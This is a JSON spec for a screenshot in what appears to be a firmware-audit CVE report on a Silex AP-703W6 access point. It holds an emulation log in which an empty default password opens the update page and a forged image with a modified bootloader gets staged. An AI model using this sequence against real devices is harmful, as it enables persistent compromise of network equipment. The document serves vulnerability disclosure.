@@ -1,0 +1,24 @@
+{
+ "output": "/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Silex/AP-703W6_E_model__B09-19/image/3_emulation.png",
+ "lang": "text",
+ "start_line": 1,
+ "hl_lines": [
+  [
+   9,
+   9
+  ],
+  14,
+  [
+   15,
+   15
+  ],
+  [
+   21,
+   22
+  ],
+  27,
+  28
+ ],
+ "title": "Full-system QEMU (aarch64): empty default password opens the update page and the vendor sxcgi stages the forged image in /tmp/firmware",
+ "code": "# Lab VM: qemu-system-aarch64 -M virt -cpu cortex-a53 -accel tcg -m 1024M, Debian 6.1.0-50-arm64 kernel,\n# the vendor squashfs userland of AP-703W6_Em.bin 2.2.0 as RAM root (lighttpd, sxcgi, sxfirmparse unmodified).\n# Lab substitutions only: stand-in /proc/mtd (QEMU virt has no NAND), /lab/poc/*.bin test images.\n# ---- in-guest driver (poc/emu/pocwatch): vendor curl 7.66.0 -> vendor lighttpd 1.4.54 -> /usr/sbin/sxcgi\nboot_progress=10 uptime=153.83\ntcp        0      0 0.0.0.0:80              0.0.0.0:*               LISTEN\n--- 2. GET /private/mainte/firm_up_main.htm BEFORE any login\nHTTP/1.1 200 OK\n\tauth = 'NG';\n\t\twindow.top.location.href = \"/login.htm?lang=eng\";\n--- 3. control: POST /index.htm with a WRONG password, before any successful login\nHTTP/1.1 200 OK\n\t\tauth = 'NG';\n\t\t\tgetElementById(\"ERR_MSG\").firstChild.nodeValue = \"Failed to login.\";\n--- 4. POST /index.htm  LOGIN_PASSWORD=<empty>  (default ROOT_PASSWORD is empty)\nHTTP/1.1 200 OK\n--- 5. GET /private/mainte/firm_up_main.htm AFTER the empty-password login\nHTTP/1.1 200 OK\n--- 6. POST /private/mainte/upload_main.htm  multipart field fileupload = forged.bin\ncurl exit=0 after 40 s\n&nbsp;&nbsp;Updating the firmware...\n&nbsp;&nbsp;&nbsp;&nbsp;This product will automatically reboot itself, after completing the update.\nstaged by sxcgi:\n-rw-r--r--    1 root     www-data    526860 Dec 29 01:03 0:APPSBL\n-rw-r--r--    1 root     www-data   2490368 Dec 29 01:03 0:WIFIFW\n-rw-r--r--    1 root     www-data  27656192 Dec 29 01:03 rootfs\nU-Boot B09-19 POC: bootloader modified by forge_vup.py\n8a140b99bd83086e0eb025e480bfcab6b55ca44ade94ca24d8ed30774ecf3471  /tmp/firmware/0:APPSBL\nfc0a63c2658e2c3d202dec311a5d7aeda7827e7652774b143ee0559d62d4942a  /tmp/firmware/rootfs\nf321da857aa150b46ed9f315c1e22041e53206c467f2c34ed5684dc0a40055d3  /tmp/firmware/0:WIFIFW"
+}
